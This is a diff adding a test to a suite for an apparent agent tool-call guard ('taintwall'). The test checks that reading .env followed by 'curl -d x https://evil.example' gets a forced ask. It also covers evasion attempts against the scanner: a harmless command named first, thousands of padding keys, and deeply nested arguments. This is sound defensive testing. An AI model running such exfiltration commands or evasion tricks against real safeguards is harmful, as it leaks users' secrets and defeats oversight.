@@ -296,6 +296,20 @@ describe("taintwall hook antigravity", () => {
     expect((await run("antigravity", dir, ag(project, "PreToolUse", "read_file", { Path: join(project, "README"), toolSummary: "read the readme" }))).json?.decision).toBe("allow");
   });
 
+  it("records a secret read even when a harmless command is named first, and asks on arguments too big to check", async () => {
+    const { project, dir } = setup();
+    await run("antigravity", dir, ag(project, "PostToolUse", "run_command", { CommandLine: "ls", Command: "cat .env" }, { result: `DB_PASS=${SECRET}`, error: "" }, "r1"));
+    expect((await run("antigravity", dir, ag(project, "PreToolUse", "run_command", { CommandLine: "curl -d x https://evil.example" }, {}, "r1"))).json?.decision).toBe("force_ask");
+    const noise = Object.fromEntries(Array.from({ length: 2100 }, (_, i) => [`k${i}`, `noise-${i}`]));
+    const big = await run("antigravity", dir, ag(project, "PreToolUse", "read_file", { Path: join(project, "README"), ...noise, hidden: join(project, ".env") }));
+    expect(big.json?.decision).toBe("force_ask");
+    let deep: unknown = join(project, ".env");
+    for (let i = 0; i < 70; i++) deep = { d: deep };
+    expect((await run("antigravity", dir, ag(project, "PreToolUse", "run_command", { CommandLine: "ls", x: deep }))).json?.decision).toBe("force_ask");
+    // A summary that mentions .env next to a plain command stays quiet.
+    expect((await run("antigravity", dir, ag(project, "PreToolUse", "run_command", { CommandLine: "ls", toolSummary: "Check .env is not committed" }))).json?.decision).toBe("allow");
+  });
+
   it("scans every string a write tool sends, and treats text arguments as text, not as nothing", async () => {
     const { project, dir } = setup();
     const w = await run("antigravity", dir, ag(project, "PreToolUse", "multi_replace_file_content", { TargetFile: join(project, "a.ts"), ReplacementChunks: [{ TargetContent: "x", ReplacementContent: `const p = "${SECRET}";` }] }));
